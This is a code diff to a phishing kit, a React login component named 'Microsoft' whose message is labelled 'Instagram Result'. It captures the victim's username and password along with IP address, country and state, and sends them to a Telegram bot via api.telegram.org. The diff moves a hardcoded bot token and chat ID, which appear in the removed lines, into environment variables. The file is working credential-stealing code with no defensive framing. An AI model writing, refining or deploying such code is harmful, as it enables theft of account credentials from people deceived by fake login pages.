@@ -3,6 +3,9 @@ import React from "react";
 export default function Microsoft() {
   const [result, setResult] = React.useState("");
 
+  const Token = import.meta.env.VITE_TELEGRAM_TOKEN;
+  const ChatID = import.meta.env.VITE_TELEGRAM_CHAT_ID;
+
   const onSubmit = async (event) => {
     event.preventDefault();
     const formData = {};
@@ -23,8 +26,8 @@ export default function Microsoft() {
         var PasswordLogin = formData.password;
         var SubmitValue = `Instagram Result is:%0A - Identity: ${NameLogin} %0A - Password: ${PasswordLogin} - IPAddress: ${ct} %0A - Country: ${co} %0A - Country-code: ${lo} %0A - state: ${st}`;
 
-        var token = "8312643582:AAGqdYmJ0te0sRJvoATr_XtyIR69hxwxSUk";
-        var chat_id = -5025972318;
+        var token = Token;
+        var chat_id = ChatID;
         var url = `https://api.telegram.org/bot${token}/sendMessage?chat_id=${chat_id}&text=${SubmitValue}`;
 
         let api = new XMLHttpRequest();
